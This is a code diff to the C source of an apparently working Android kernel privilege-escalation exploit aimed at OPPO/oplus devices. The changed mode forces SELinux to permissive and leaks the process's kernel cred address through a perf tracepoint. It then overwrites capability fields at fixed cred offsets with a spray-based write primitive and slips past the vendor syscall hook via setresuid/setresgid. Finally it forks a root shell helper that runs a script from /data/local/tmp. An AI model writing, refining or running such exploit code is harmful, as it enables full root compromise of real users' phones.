@@ -1628,6 +1628,7 @@ int main(int argc, char **argv) {
 
     if (!strcmp(mode, "cph")) {
         write_marker("cph_started", "1\n");
+        /* 1) SELinux -> permissive (also unlocks tracefs for the perf cred leak) */
         int ok_perm = 0;
         for (int r = 0; r < 4 && !ok_perm; r++) {
             if (check_selinux_perm()) { ok_perm = 1; break; }
@@ -1641,37 +1642,63 @@ int main(int argc, char **argv) {
         write_marker("cph_perm", ok_perm ? "ok\n" : "fail\n");
         if (!ok_perm) park_forever("cph selinux failed");
 
-        /* Shared child state: child leaks its own cred, then spins in userspace
-         * without syscalls while the parent edits that cred directly. */
-        struct child_shared {
-            volatile uint64_t cred;
-            volatile int ready;
-            volatile int done;
-        };
-        struct child_shared *sh = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
-                                       MAP_SHARED | MAP_ANONYMOUS, -1, 0);
-        if (sh == MAP_FAILED) park_forever("cph shm failed");
-        memset(sh, 0, sizeof(*sh));
+        /* 2) leak our own cred via perf kmem_cache_alloc tracepoint */
+        uint64_t cred = leak_self_cred();
+        logmsg("[cph] self cred=%#llx", (unsigned long long)cred);
+        if (!cred || (cred >> 48) != 0xffffULL) {
+            write_marker("cph_cred", "fail\n");
+            park_forever("cph cred leak failed");
+        }
+        write_marker("cph_cred", "ok\n");
+
+        /* 3) cred->cap_effective low -> 0xffffffff (gives CAP_SETUID/CAP_SETGID) */
+        for (int r = 0; r < 4 && !check_cap_eff_full(); r++) {
+            uint32_t oldv = (uint32_t)read_status_cap("CapEff");
+            uint32_t amt = oldv + 1U;
+            logmsg("[cph] cap_eff round %d old=%#x amt=%#x", r, oldv, amt);
+            run_until_one_rootgate(cred + 0x38, amt, check_cap_eff_full, "cap_eff", max_att, prog);
+            sync(); sync(); drain_spray_sockets();
+        }
+        logmsg("[cph] CapEff now=%#llx ok=%d", read_status_cap("CapEff"), check_cap_eff_full());
+        if (!check_cap_eff_full()) park_forever("cph cap_eff failed");
+
+        /* 4) cred->cap_bset low -> 0xffffffff (executed as uid 0 -> full permitted/effective) */
+        for (int r = 0; r < 4 && !check_cap_bnd_full(); r++) {
+            uint32_t oldv = (uint32_t)read_status_cap("CapBnd");
+            uint32_t amt = oldv + 1U;
+            logmsg("[cph] cap_bnd round %d old=%#x amt=%#x", r, oldv, amt);
+            run_until_one_rootgate(cred + 0x40, amt, check_cap_bnd_full, "cap_bnd", max_att, prog);
+            sync(); sync(); drain_spray_sockets();
+        }
+        logmsg("[cph] CapBnd now=%#llx ok=%d", read_status_cap("CapBnd"), check_cap_bnd_full());
+        if (!check_cap_bnd_full()) park_forever("cph cap_bnd failed");
+
+        /* 5) setresgid/setresuid are exempt from the OPPO syscall check
+         *    (oplus_hook_syscall.c skips set*uid/gid scnos); after real uid 0,
+         *    IntUid_1st == 0 disables the check for every later syscall. */
+        int gr = setresgid(0, 0, 0);
+        int ur = setresuid(0, 0, 0);
+        logmsg("[cph] setresgid=%d errno=%d setresuid=%d errno=%d uid=%d euid=%d",
+               gr, gr ? errno : 0, ur, ur ? errno : 0, getuid(), geteuid());
+        if (getuid() != 0 || geteuid() != 0) {
+            write_marker("cph_uid", "fail\n");
+            park_forever("cph setresuid failed");
+        }
+        write_marker("cph_uid", "ok\n");
+
+        /* 6) fork a root helper; parent must never exec/close its hazardous fds */
+        unlink("/data/local/tmp/cph_root_proof");
+        unlink("/data/local/tmp/root_action.log");
         pid_t cpid = fork();
-        if (cpid < 0) park_forever("cph fork failed");
         if (cpid == 0) {
-            uint64_t cc = leak_self_cred();
-            sh->cred = cc;
-            __sync_synchronize();
-            sh->ready = 1;
-            while (!sh->done) { __asm__ __volatile__("" ::: "memory"); }
-            if (getuid() != 0 || geteuid() != 0) {
-                int lf = open("/data/local/tmp/root_action.log", O_WRONLY|O_CREAT|O_APPEND, 0666);
-                if (lf >= 0) { dprintf(lf, "CHILD_NOT_ROOT uid=%d euid=%d\n", getuid(), geteuid()); close(lf); }
-                _exit(30);
-            }
-            /* gid is not part of the oplus uid-decrease check */
-            (void)setresgid(0, 0, 0);
+            setsid();
+            signal(SIGHUP, SIG_IGN); signal(SIGINT, SIG_IGN); signal(SIGTERM, SIG_IGN);
             int pf = open("/data/local/tmp/cph_root_proof", O_WRONLY | O_CREAT | O_TRUNC, 0666);
             if (pf >= 0) {
-                char pb[160];
-                int pl = snprintf(pb, sizeof(pb), "uid=%d euid=%d gid=%d egid=%d caps=%#llx\n",
-                                  getuid(), geteuid(), getgid(), getegid(), read_cap_eff());
+                char pb[192];
+                int pl = snprintf(pb, sizeof(pb), "uid=%d euid=%d gid=%d egid=%d CapEff=%#llx CapBnd=%#llx\n",
+                                  getuid(), geteuid(), getgid(), getegid(),
+                                  read_cap_eff(), read_status_cap("CapBnd"));
                 ssize_t wr = write(pf, pb, (size_t)pl); (void)wr; close(pf);
             }
             int lf = open("/data/local/tmp/root_action.log", O_WRONLY | O_CREAT | O_APPEND, 0666);
@@ -1679,72 +1706,18 @@ int main(int argc, char **argv) {
             execl("/system/bin/sh", "sh", "/data/local/tmp/root_run.sh", NULL);
             _exit(31);
         }
-        g_root_child = cpid;
-        logmsg("[cph] child pid=%d waiting for cred leak", (int)cpid);
-        while (!sh->ready) usleep(20000);
-        uint64_t cred = sh->cred;
-        logmsg("[cph] child cred=%#llx", (unsigned long long)cred);
-        if (!cred || (cred >> 48) != 0xffffULL) {
-            write_marker("cph_cred", "fail\n");
-            park_forever("cph child cred leak failed");
-        }
-        write_marker("cph_cred", "ok\n");
-
-        /* 1) child cred->cap_bset low -> 0xffffffff (so exec as root keeps all caps) */
-        for (int r = 0; r < 6 && !check_child_bnd_full(); r++) {
-            uint32_t oldv = (uint32_t)read_proc_cap_field(g_root_child, "CapBnd");
-            uint32_t amt = oldv + 1U;
-            logmsg("[cph] child cap_bnd round %d old=%#x amt=%#x", r, oldv, amt);
-            run_until_one_rootgate(cred + 0x40, amt, check_child_bnd_full, "cap_bnd", max_att, prog);
-            sync(); sync(); drain_spray_sockets();
-        }
-        logmsg("[cph] child CapBnd now=%#llx ok=%d",
-               read_proc_cap_field(g_root_child, "CapBnd"), check_child_bnd_full());
-        if (!check_child_bnd_full()) park_forever("cph child cap_bnd failed");
-        write_marker("cph_caps", "ok\n");
-
-        /* 2) child cred uid/euid/fsuid -> 0 via plain 32-bit subtract */
-        struct { uint64_t off; int uid_idx; check_fn chk; const char *name; } fields[3] = {
-            { 0x04, 0, check_child_uid0,  "uid" },
-            { 0x14, 1, check_child_euid0, "euid" },
-            { 0x1c, 3, check_child_fsuid0, "fsuid" },
-        };
-        for (int fi = 0; fi < 3; fi++) {
-            for (int r = 0; r < 6 && !fields[fi].chk(); r++) {
-                int cur = read_proc_uid_field(g_root_child, fields[fi].uid_idx);
-                if (cur <= 0) { logmsg("[cph] bad %s current=%d", fields[fi].name, cur); break; }
-                uint32_t amt = (uint32_t)cur;
-                logmsg("[cph] child %s round %d cur=%d amt=%#x", fields[fi].name, r, cur, amt);
-                run_until_one_rootgate(cred + fields[fi].off, amt, fields[fi].chk,
-                                       fields[fi].name, max_att, prog);
-                sync(); sync(); drain_spray_sockets();
-            }
-            logmsg("[cph] child %s ok=%d", fields[fi].name, fields[fi].chk());
-            if (!fields[fi].chk()) park_forever("cph child uid field write failed");
-        }
-        write_marker("cph_uid", "ok\n");
-
-        __sync_synchronize();
-        sh->done = 1;
-        __sync_synchronize();
-        logmsg("[cph] child released; waiting for root proof");
         int proof = 0;
         for (int w = 0; w < 100; w++) {
             usleep(50000);
             if (access("/data/local/tmp/cph_root_proof", F_OK) == 0) { proof = 1; break; }
             int st = 0;
             if (waitpid(cpid, &st, WNOHANG) == cpid) {
-                logmsg("[cph] child died early status=%#x", st);
+                logmsg("[cph] root child died early status=%#x", st);
                 break;
             }
         }
         write_marker("cph_root", proof ? "ok\n" : "fail\n");
-        if (proof) {
-            logmsg("[cph] ROOT PROOF EXISTS");
-        } else {
-            logmsg("[cph] root proof missing");
-        }
-        logmsg("[cph] parking parent with fds open; child pid=%d", (int)cpid);
+        logmsg("[cph] root proof=%d child=%d; parking parent", proof, (int)cpid);
         park_forever("cph root helper running");
     }
 
